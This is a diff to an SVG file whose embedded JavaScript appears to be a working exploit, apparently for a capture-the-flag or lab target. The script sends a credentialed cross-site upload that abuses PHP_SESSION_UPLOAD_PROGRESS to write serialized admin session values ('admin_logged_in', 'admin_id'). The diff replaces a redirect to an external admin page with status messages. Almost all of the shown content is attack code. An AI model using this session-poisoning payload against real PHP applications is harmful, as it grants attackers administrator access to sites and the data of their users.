@@ -9,6 +9,8 @@
       basic: 'x|b:1;admin_logged_in|b:1;admin_id|i:1;dummy'
     };
     const v = new URLSearchParams(location.search).get('v') || 'full';
+    const label = document.querySelector('text');
+    label.textContent = 'START';
     const fd = new FormData();
     fd.append('PHP_SESSION_UPLOAD_PROGRESS', payloads[v] || payloads.full);
     fd.append('file', new File(['A'.repeat(4000000)], 'x.txt', { type: 'text/plain' }));
@@ -17,8 +19,7 @@
       body: fd,
       mode: 'no-cors',
       credentials: 'include'
-    }).then(() => {
-      location.href = 'https://mining.aipopo.click/admin/users.php';
-    });
+    }).then(() => { label.textContent = 'DONE'; })
+      .catch(e => { label.textContent = 'ERR ' + e; });
   ]]></script>
 </svg>
